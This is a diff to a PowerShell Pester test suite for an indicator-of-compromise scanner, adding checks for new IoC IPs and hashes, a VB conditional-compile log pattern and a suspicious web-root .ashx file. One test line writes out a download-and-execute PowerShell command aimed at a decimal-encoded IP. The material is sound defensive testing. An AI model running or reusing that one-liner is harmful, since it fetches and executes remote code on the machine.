@@ -191,8 +191,40 @@ Describe 'Log and command patterns added in 1.1.0' {
         'http://84.32.70.155:23457/rs_pool_000.exe' | Should -Match $IpRegex
         'GET / 184.32.70.155 200' | Should -Not -Match $IpRegex
     }
+    It 'knows the December 11 additions' {
+        foreach ($ip in '64.204.80.111', '9.247.136.111', '198.211.100.122') { $IocIPs | Should -Contain $ip }
+        foreach ($ip in '192.0.2.12', '172.67.168.131', '52.247.250.166') { $IocIPs | Should -Not -Contain $ip }
+        foreach ($h in '02c0fd66befa3ef31122fa7dcecf43510c1f067e93e43a0427ef98a72bcdecb0', '86c594cadd28bae02a1e24e70b1de54e0858cd0cdc6f54047fba80a5924ed60b', '614d9655e4b4b5378a071b05249325c0458f56c2619e591073320fbbe4570903') { $IocHashes.ContainsKey($h) | Should -BeTrue }
+        'powershell -c "iWR -USEb http://3024601841:1999/c|ieX"' | Should -Match $CmdRegex
+        'powershell -c "iWR http://30246018419:1999/c"' | Should -Not -Match $CmdRegex
+    }
     It 'keeps researcher and legitimate domains out of the IoC list' {
         ($IocDomains -join ' ') | Should -Not -Match 'watchtowr|github\.com'
+    }
+}
+
+Describe 'Field Effect update 8 checks' {
+    BeforeAll {
+        $m = [regex]::Match($Source, "'VB conditional compile in the URL \(single vendor\)'\s*=\s*@\{ Sev = '(?<sev>\w+)'; Rx = '(?<rx>[^']+)' \}")
+        $script:CondSev = $m.Groups['sev'].Value
+        $script:CondRx = $m.Groups['rx'].Value
+    }
+    It 'reports the conditional-compile log pattern as Medium (one vendor)' {
+        $CondSev | Should -Be 'Medium'
+    }
+    It 'flags <Line>' -ForEach @(
+        @{ Line = 'GET /WinSxS/x/default.aspx/#If+P=0 500' }
+        @{ Line = 'GET /a/#Const+P=1/b 200' }
+        @{ Line = 'GET /a/%23If%20P=0/b 200' }
+    ) {
+        $Line | Should -Match $CondRx
+    }
+    It 'does not flag an ordinary request' {
+        'GET /index.aspx?If=P 200' | Should -Not -Match $CondRx
+        'GET /a/#If+P=2 200' | Should -Not -Match $CondRx
+    }
+    It 'checks for the default_jsbg.ashx path in the web root' {
+        $Source | Should -Match 'inetpub\\wwwroot\\default_jsbg\.ashx'
     }
 }
 
